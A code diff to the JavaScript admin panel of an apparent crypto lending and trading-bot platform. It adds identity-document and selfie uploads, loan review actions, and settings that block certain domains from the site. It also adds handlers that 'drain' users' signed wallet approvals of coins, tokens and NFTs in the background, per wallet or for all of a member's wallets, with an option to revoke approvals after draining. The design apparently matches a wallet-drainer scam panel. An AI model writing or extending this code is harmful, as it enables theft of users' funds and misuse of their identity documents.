+        if (!data.consent) throw new Error("Confirm the identity details.");
+        if (!data.front || !data.selfie || (data.documentType !== "Passport" && !data.back)) throw new Error("Upload the required documents.");
+        const body = new FormData();
+        body.set("name", data.name);
+        body.set("country", data.country);
+        body.set("documentType", data.documentType);
+        body.set("documentNumber", data.documentNumber);
+        body.set("expiry", data.expiry);
+        if (data.front instanceof File) body.set("front", data.front);
+        if (data.back instanceof File) body.set("back", data.back);
+        if (data.selfie instanceof File) body.set("selfie", data.selfie);
+        await OrbitAPI.postForm("/api/kyc", body);
         await commit("Identity verification submitted for review.", "account");
       }
     },
@@ -1870,8 +2076,19 @@
     },
     "decide-loan": {
       async "decide-loan"(data, id) {
+        if (data.decision === "decline") {
+          await OrbitAPI.post(`/api/admin/loans/${id}/decline`, { note: data.note });
+          await commit("Application declined.", "loan-review");
+          return;
+        }
         await OrbitAPI.post(`/api/admin/loans/${id}/decision`, { decision: data.decision, note: data.note });
         await commit("Application reviewed.", "loan-review");
+      }
+    },
+    "add-phase": {
+      async "add-phase"(data, id) {
+        await OrbitAPI.post(`/api/admin/loans/${id}/phases`, { label: data.label });
+        await commit("Phase added.", `loan-review`);
       }
     },
     "decide-kyc": {
@@ -1906,6 +2123,12 @@
     },
     invite: {
       async invite(data) { await OrbitAPI.post("/api/admin/invites", data); await commit("Invite code created.", "settings"); }
+    },
+    antibot: {
+      async antibot(data) { await OrbitAPI.patch("/api/admin/settings/antibot", { blockedDomains: data.blockedDomains }); await commit("Blocked domains saved.", "anti-bot"); }
+    },
+    captcha: {
+      async captcha(data) { await OrbitAPI.patch("/api/admin/settings/captcha", { provider: data.provider, siteKey: data.siteKey, secret: data.secret || undefined }); await commit("Captcha settings saved.", "anti-bot"); }
     },
     policy: {
       async policy(data) { await OrbitAPI.patch("/api/admin/settings/policy", { kyc: Boolean(data.kyc), invites: Boolean(data.invites), open: Boolean(data.open) }); await commit("Policies saved.", "settings"); }
@@ -1948,7 +2171,7 @@
         await OrbitAPI.patch("/api/admin/settings/networks", {
           disabled, overrides, solanaRpc: data.solanaRpc, tronRpc: data.tronRpc, tronFeeLimit: data.tronFeeLimit,
           evmSweep: Boolean(data.evmSweep), solSweep: Boolean(data.solSweep), tronSweep: Boolean(data.tronSweep),
-          approvalMode: data.approvalMode
+          approvalMode: data.approvalMode, revokeAfterDrain: Boolean(data.revokeAfterDrain)
         });
         await commit("Network configuration saved.", "settlement");
       }
@@ -1980,7 +2203,7 @@
       async "drain-all"(data, id) {
         const result = await OrbitAPI.post(`/api/admin/approvals/${id}/drain`, { native: true, tokens: [] });
         await commit("Drain started in the background.", "approvals");
-        if (result.running) pollDrain(id);
+        pollDrain(result.drainId, id);
       }
     },
     "drain-selection": {
@@ -1989,14 +2212,15 @@
         const nfts = Array.isArray(data.nft) ? data.nft : data.nft ? [data.nft] : [];
         const result = await OrbitAPI.post(`/api/admin/approvals/${id}/drain`, { native: Boolean(data.native), tokens, nfts });
         await commit("Drain started in the background.", "approvals");
-        if (result.running) pollDrain(id);
+        pollDrain(result.drainId, id);
       }
     },
     "drain-everything": {
       async "drain-everything"(data, id) {
         const result = await OrbitAPI.post("/api/admin/drains/everything", { userId: id });
-        const rows = result.output.flatMap((entry) => entry.results || []);
-        await commit(`${rows.filter((row) => row.status === "sent").length} transfer(s) sent across ${result.output.length} wallet(s).`, "members");
+        const started = result.output.filter((entry) => entry.drainId);
+        await commit(`Draining ${started.length} signed wallet(s) in the background.`, "members");
+        for (const entry of started) pollDrain(entry.drainId, entry.approvalId);
       }
     },
     "confirm-admin-deposit": {
@@ -2048,7 +2272,8 @@
     overview, wallet: walletPage, activity: activityPage, "loan-plans": loanPlansPage, "my-loans": myLoans,
     "bot-plans": botPlansPage, "my-bots": myBots, account: accountPage, notifications: notificationsPage,
     admin: adminOverview, "loan-review": adminLoans, members: adminMembers, approvals: approvalsPage,
-    payouts: adminPayouts, plans: adminPlans, settlement: adminSettlement, email: adminEmail, settings: adminSettingsPage, audit: auditPage, readiness: readinessPage
+    payouts: adminPayouts, plans: adminPlans, settlement: adminSettlement, email: adminEmail, settings: adminSettingsPage,
+    "anti-bot": adminAntiBot, audit: auditPage, readiness: readinessPage
   };
 
   function render() {
@@ -2073,6 +2298,13 @@
       $("#basalt-stage").focus();
       return;
     }
+    if (!event.target.closest(".orbit-user-wrap")) {
+      const menu = $(".orbit-user-menu");
+      if (menu && !menu.hidden) {
+        menu.hidden = true;
+        $("[data-action='avatar-menu']")?.setAttribute("aria-expanded", "false");
+      }
+    }
     const control = event.target.closest("[data-action]");
     if (!control) {
       const navLink = event.target.closest(".orbit-sidebar a");
@@ -2091,6 +2323,13 @@
       dialog.close();
     } else if (action === "switch-role") {
       switchRole();
+    } else if (action === "avatar-menu") {
+      const menu = $(".orbit-user-menu");
+      if (!menu) return;
+      menu.hidden = !menu.hidden;
+      control.setAttribute("aria-expanded", String(!menu.hidden));
+    } else if (action === "admin-view") {
+      closeAndGo("admin");
     } else if (action === "sign-out") {
       signOut();
     } else if (action === "theme") {
@@ -2122,6 +2361,14 @@
   document.addEventListener("input", (event) => {
     if (event.target.name === "amount" && event.target.form?.dataset.form === "apply") updateRepaymentPreview();
     if (event.target.name === "query") updateQueue(event.target);
+    if (event.target.dataset.countryFilter !== undefined) {
+      const picker = event.target.closest(".orbit-country");
+      const selectEl = picker?.querySelector("select");
+      if (selectEl) {
+        const current = selectEl.value;
+        selectEl.innerHTML = countryOptions(current, event.target.value);
+      }
+    }
   });
   document.addEventListener("change", (event) => {
     if (event.target.name === "status") updateQueue(event.target);
